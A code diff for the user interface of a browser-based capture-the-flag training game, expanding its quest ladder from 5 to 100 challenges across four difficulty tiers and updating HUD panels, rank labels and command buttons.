+      'aria-label': 'Interactive 6-Panel Multi-HUD 100-Challenge CTF Arena'
     }, [
       SEC.el('div', { className: 'cmd-ctf-hud-banner' }, [
         SEC.el('div', { className: 'cmd-ctf-hud-banner__title' }, [
           SEC.el('span', { className: 'hud-diode hud-diode--cyan' }),
-          SEC.el('span', { text: 'FS-OS MULTI-HUD // 6-PANEL CTF ARENA' })
+          SEC.el('span', { text: 'FS-OS MULTI-HUD // 100-QUEST CTF ARENA' })
         ]),
         SEC.el('div', { className: 'cmd-ctf-hud-seals' }, [...ctfSealPills, ctfMobileBackBtn])
       ]),
-      SEC.el('div', { className: 'cmd-ctf-hud-grid' }, ctfMiniTerms)
+      ctfOpsRibbonEl,
+      SEC.el('div', { className: 'cmd-ctf-hud-grid' }, ctfMiniTerms),
+      ctfExplorerPopEl
     ]);
 
     function toggleMobileCtfHudDrawer(forceOpen) {
@@ -10758,33 +11236,44 @@
     }
 
     function syncCtfMultiHudSeals() {
-      const unlockedRole = getTerminalRole();
-      const effectiveRank = Math.max(ctfQuestState.rank, unlockedRole === 'user' ? 3 : 0, ctfStageIdx);
+      const tc = getTierSolvedCounts();
+      const rank = ctfQuestState.rank;
+      const labels = [
+        `EASY ${tc.easy}/25`,
+        `NORM ${tc.normal}/30`,
+        `HARD ${tc.hard}/25`,
+        `ELITE ${tc.elite}/20`,
+        `RANK ${rank}/9`
+      ];
+      const states = [
+        tc.easy >= 25 ? 'is-cleared' : 'is-current',
+        tc.normal >= 30 ? 'is-cleared' : (rank >= 2 ? 'is-current' : ''),
+        tc.hard >= 25 ? 'is-cleared' : (rank >= 4 ? 'is-current' : ''),
+        tc.elite >= 20 ? 'is-cleared' : (rank >= 6 ? 'is-current' : ''),
+        rank >= 9 ? 'is-cleared' : (rank >= 3 ? 'is-current' : '')
+      ];
       ctfSealPills.forEach((pill, idx) => {
+        pill.textContent = labels[idx] || '';
         pill.classList.remove('is-current', 'is-cleared');
-        if (idx < effectiveRank) {
-          pill.classList.add('is-cleared');
-        } else if (idx === effectiveRank) {
-          pill.classList.add('is-current');
-        }
+        if (states[idx]) pill.classList.add(states[idx]);
       });
+      if (typeof updateUpperOpsTelemetry === 'function') updateUpperOpsTelemetry();
+      if (ctfExplorerPopEl && !ctfExplorerPopEl.classList.contains('is-hidden')) {
+        renderCtfExplorerModal();
+      }
     }
 
     function refreshCtfQuestHudPanel() {
       if (!ctfTty1Body) return;
       ctfTty1Body.textContent = '';
       const active = getActiveQuest();
-      appendMiniLine(ctfTty1Body, `fs-os@tty1:~$ quests --rank (${ctfQuestState.xp} XP)`, 'cmd');
-      CTF_QUEST_CHAIN.forEach((q) => {
-        const done = ctfQuestState.solvedQuests.includes(q.id);
-        const cur = !done && active && active.id === q.id;
-        appendMiniLine(
-          ctfTty1Body,
-          `${done ? '[✓]' : (cur ? '[►]' : '[#]')} ${q.id} (${q.artifact}) -> R${q.rankNum} +${q.xp}XP`,
-          done ? 'ok' : (cur ? 'warn' : 'dim'),
-          cur
-        );
-      });
+      const tc = getTierSolvedCounts();
+      appendMiniLine(ctfTty1Body, `fs-os@tty1:~$ quests --status (${ctfQuestState.solvedQuests.length}/100 • ${ctfQuestState.xp} XP)`, 'cmd');
+      appendMiniLine(ctfTty1Body, `[${tc.easy >= 25 ? '✓' : '►'}] EASY   001-025 (${tc.easy}/25) +100XP [OPEN]`, tc.easy >= 25 ? 'ok' : 'warn');
+      appendMiniLine(ctfTty1Body, `[${tc.normal >= 30 ? '✓' : (ctfQuestState.rank >= 2 ? '►' : '#')}] NORMAL 026-055 (${tc.normal}/30) +200XP [R2+]`, ctfQuestState.rank >= 2 ? 'sys' : 'dim');
+      appendMiniLine(ctfTty1Body, `[${tc.hard >= 25 ? '✓' : (ctfQuestState.rank >= 4 ? '►' : '#')}] HARD   056-080 (${tc.hard}/25) +350XP [R4+]`, ctfQuestState.rank >= 4 ? 'sys' : 'dim');
+      appendMiniLine(ctfTty1Body, `[${tc.elite >= 20 ? '✓' : (ctfQuestState.rank >= 6 ? '►' : '#')}] ELITE  081-100 (${tc.elite}/20) +500XP [R6+]`, ctfQuestState.rank >= 6 ? 'ok' : 'dim');
+      appendMiniLine(ctfTty1Body, `> ACTIVE: ${active ? `${active.id} (${active.title.slice(0, 26)})` : 'ALL DONE'}`, 'ok', true);
       syncCtfMultiHudSeals();
     }
 
@@ -10826,6 +11315,9 @@
 
       ctfHudStageEl.classList.add('is-active');
       syncCtfMultiHudSeals();
+      hydrateVisitorIpTelemetry();
+      syncDockButtonStates();
+      if (ctfExplorerPopEl) ctfExplorerPopEl.classList.add('is-hidden');
       [ctfTty1Body, ctfTty2Body, ctfTty3Body, ctfTty4Body, ctfTty5Body, ctfTty6Body].forEach((b) => { b.textContent = ''; });
 
       // Staggered 1-by-1 Sci-Fi 6-Panel Multi-HUD Boot Pop-In (CyberDeckOS style!)
@@ -10837,32 +11329,36 @@
         ctfHudTimers.push(tid);
       });
 
-      // TTY1: Live 5-Quest CTF Ladder & Rank Elevation Mechanics
+      // TTY1: Live 100-Quest 4-Tier CTF Ladder & Rank Elevation
+      const tcBoot = getTierSolvedCounts();
+      const curBoot = getActiveQuest();
       const tty1Lines = [
-        [`fs-os@tty1:~$ quests --ladder (${ctfQuestState.xp} XP)`, 'cmd'],
-        ...CTF_QUEST_CHAIN.map((q) => {
-          const done = ctfQuestState.solvedQuests.includes(q.id);
-          const cur = !done && getActiveQuest()?.id === q.id;
-          return [`${done ? '[✓]' : (cur ? '[►]' : '[#]')} ${q.id} (${q.artifact}) -> R${q.rankNum} +${q.xp}XP`, done ? 'ok' : (cur ? 'warn' : 'dim')];
-        }),
-        ['> Clear OP-01..OP-03 -> Unlock Sector Mirage, climb to Rank 5!', 'sys']
+        [`fs-os@tty1:~$ quests --all (${ctfQuestState.solvedQuests.length}/100 • ${ctfQuestState.xp} XP)`, 'cmd'],
+        [`[${tcBoot.easy >= 25 ? '✓' : '►'}] EASY   001-025 (${tcBoot.easy}/25) +100XP [R0 OPEN]`, 'ok'],
+        [`[${ctfQuestState.rank >= 2 ? '►' : '#'}] NORMAL 026-055 (${tcBoot.normal}/30) +200XP [RANK 2+]`, ctfQuestState.rank >= 2 ? 'sys' : 'dim'],
+        [`[${ctfQuestState.rank >= 4 ? '►' : '#'}] HARD   056-080 (${tcBoot.hard}/25) +350XP [RANK 4+]`, ctfQuestState.rank >= 4 ? 'sys' : 'dim'],
+        [`[${ctfQuestState.rank >= 6 ? '►' : '#'}] ELITE  081-100 (${tcBoot.elite}/20) +500XP [RANK 6+]`, ctfQuestState.rank >= 6 ? 'warn' : 'dim'],
+        [`> ACTIVE: ${curBoot ? `${curBoot.id} — ${curBoot.title.slice(0, 28)}` : 'READY'}`, 'warn']
       ];
-      streamMiniTerm(ctfTty1Body, tty1Lines, 140, 90);
+      streamMiniTerm(ctfTty1Body, tty1Lines, 140, 85);
 
-      // TTY2: Interactive 14-Tool CTF Playbook + Clickable Directives
+      // TTY2: Interactive Tier Hop & 14-Tool CTF Playbook
       streamMiniTerm(ctfTty2Body, [
-        ['fs-os@tty2:~$ tools --quick', 'cmd'],
-        ['  quests | challenge | flag <ans> | rank', 'ok'],
-        ['  b64dec | hex2txt | xor | rot13 | caesar', 'sys'],
-        ['  jwtdec | atbash | bin2txt | cidr | chmod', 'sys'],
-        ['  ls | cat <file> | grep | hash | rev', 'warn']
-      ], 290, 90, () => {
+        ['fs-os@tty2:~$ hop --menu // 100 CTF TASKS', 'cmd'],
+        ['  quests [easy|normal|hard|elite] | hop <1-100>', 'ok'],
+        ['  b64dec | hex2txt | xor | rot13 | caesar | rev', 'sys'],
+        ['  jwtdec | atbash | bin2txt | cidr | chmod | hash', 'sys']
+      ], 290, 85, () => {
         const chipRow = SEC.el('div', { className: 'cmd-ctf-chips' }, [
-          ['START QUESTS', 'quests', true],
-          ['LIST TOOLS', 'tools', false],
-          ['RANDOM DRILL', 'challenge', false],
-          ['MY RANK', 'rank', false],
-          ['HINT', 'hint', false]
+          ['100 QUESTS', 'quests', true],
+          ['HOP NEXT', 'hop next', true],
+          ['EASY', 'quests easy', false],
+          ['NORMAL', 'quests normal', false],
+          ['HARD', 'quests hard', false],
+          ['ELITE', 'quests elite', false],
+          ['TRACKS', 'tracks', false],
+          ['14 TOOLS', 'tools', false],
+          ['RANK', 'rank', false]
         ].map(([lbl, cmdStr, isPrimary]) => SEC.el('button', {
           type: 'button',
           className: `cmd-ctf-chip-btn${isPrimary ? ' cmd-ctf-chip-btn--primary' : ''}`,
@@ -10876,16 +11372,16 @@
       // TTY3: Live Continuous In-World Labyrinth Sensor (ZERO internal/backend/admin mentions!)
       streamMiniTerm(ctfTty3Body, [
         ['fs-os@tty3:~$ tail -f /var/log/labyrinth/sensor.log', 'cmd'],
-        ['[INIT] Sandboxed CTF Arena armed :: 5 Quests + 18 Drills', 'ok'],
+        ['[INIT] Sandboxed CTF Arena armed :: 100 Quests + 14 Tools', 'ok'],
         ['[IDS]  Behavioral probe analyzer ACTIVE (Zero-Trust Mode)', 'sys'],
-        ['[SEAL] Ranks 1 -> 5 progressive elevation gates online', 'warn'],
+        ['[SEAL] 10 Career Ranks (0 -> 9) & 4 Difficulty Tiers live', 'warn'],
         ['[LIVE] Monitoring TTY0 commands & quest telemetry...', 'crit']
       ], 430, 95);
 
       const ambientRadarLines = [
         ['[CRYPTO] Verifying AES-256-GCM sandbox veil ......... [ OK ]', 'dim'],
         ['[SHIELD] Static client sandbox • CSP script-src self locked', 'ok'],
-        ['[QUESTS] 5 progressive CTF missions armed • 1500 XP pool', 'sys'],
+        ['[QUESTS] 100 real-world CTF quests armed • 27,250 XP pool', 'sys'],
         ['[MIRAGE] Decoy shadow layer armed against traversal probes', 'warn'],
         ['[WATCH]  Awaiting next challenger command on TTY0...', 'dim']
       ];
@@ -10908,7 +11404,9 @@
           ['waf_alert.log', 'cat waf_alert.log'],
           ['crontab.bak', 'cat crontab.bak'],
           ['auth_jwt.tok', 'cat auth_jwt.tok'],
-          ['apex_shard.enc', 'cat apex_shard.enc']
+          ['apex_shard.enc', 'cat apex_shard.enc'],
+          ['dns_zone.txt', 'cat dns_zone.txt'],
+          ['firewall.rules', 'cat firewall.rules']
         ].map(([lbl, cmdStr]) => SEC.el('button', {
           type: 'button',
           className: 'cmd-ctf-chip-btn',
@@ -10919,16 +11417,16 @@
         ctfTty4Body.scrollTop = ctfTty4Body.scrollHeight;
       });
 
-      // TTY5: Live Cycling 18-Drill & Toolkit Usage Dossier
+      // TTY5: Live Cycling Active Quest & Toolkit Usage Dossier
       const dossierFrames = [
         () => {
           const activeQ = getActiveQuest();
           return [
-            ['fs-os@tty5:~$ watch -n 4 labyr --mission', 'cmd'],
-            [`ACTIVE QUEST: ${activeQ?.id || 'OP-01'} (${activeQ?.artifact || 'signal_01.hex'})`, 'ok'],
-            [`RANK STATUS : ${CTF_RANKS[ctfQuestState.rank] || CTF_RANKS[0]}`, 'sys'],
-            [`TOTAL XP    : ${ctfQuestState.xp} / 1500 XP`, 'warn'],
-            ['COMMAND TIP : Run "quests" or "cat briefing.txt" to start!', 'dim']
+            ['fs-os@tty5:~$ watch -n 4 labyr --active-quest', 'cmd'],
+            [`ACTIVE : ${activeQ ? `${activeQ.id} [${activeQ.tierLabel}] +${activeQ.xp}XP` : 'CTF-001'}`, 'ok'],
+            [`DOMAIN : ${activeQ?.domain || 'SOC & Crypto'} — ${activeQ?.title?.slice(0, 26) || ''}`, 'sys'],
+            [`SCORE  : ${ctfQuestState.solvedQuests.length}/100 Solved • ${ctfQuestState.xp}/${CTF_TOTAL_XP_POOL} XP`, 'warn'],
+            ['CMD    : Type "quest" to read task, "flag <ans>" or "hop <1-100>"!', 'dim']
           ];
         },
         () => [
@@ -10954,15 +11452,15 @@
         dossierFrames[ctfDossierIdx]().forEach(([t, c], i, arr) => appendMiniLine(ctfTty5Body, t, c, i === arr.length - 1));
       }, 4200);
 
-      // TTY6: Classified Mystery Teaser — Pure In-World Elevation Rewards (ZERO admin/backend hints!)
+      // TTY6: 10-Rank Career Upskill Progression Roadmap (ZERO admin/backend hints!)
       streamMiniTerm(ctfTty6Body, [
-        ['fs-os@tty6:~$ cat /labyrinth/.elevation_rewards', 'cmd'],
-        ['[RANK 3 // OP-03] Unlocks SECTOR MIRAGE:', 'ok'],
-        ['  + CyberDeckOS Virtual Display + Live CyberBrowser v3.5', 'sys'],
-        ['  + Cyber Anonymous Identity Switcher & Leak Check', 'sys'],
-        ['  + Live Global Public CCTV Matrix & 3D Orbital Earth', 'sys'],
-        ['[RANK 5 // OP-05] Unlocks LABYRINTH MASTER APEX BADGE', 'crit'],
-        ['> RIDDLE: When Sector Mirage opens... can you conquer OP-04 & OP-05?', 'warn']
+        ['fs-os@tty6:~$ cat /labyrinth/.career_roadmap', 'cmd'],
+        ['[R0->R2] Solve 3 EASY   -> Unlock NORMAL Tier (026-055)', 'sys'],
+        ['[RANK 3] Solve 5 Quests -> Unlock SECTOR MIRAGE (V-Display/3D)', 'ok'],
+        ['[RANK 4] Solve 12 Quests-> Unlock HARD Tier (056-080)', 'sys'],
+        ['[RANK 6] Solve 40 Quests-> Unlock ELITE Tier (081-100)', 'warn'],
+        ['[RANK 9] Solve 100/100  -> GRANDMASTER WHITE-HAT (27,250 XP)', 'crit'],
+        ['> Every solved task teaches a real cybersecurity career skill!', 'ok']
       ], 850, 95);
     }
 
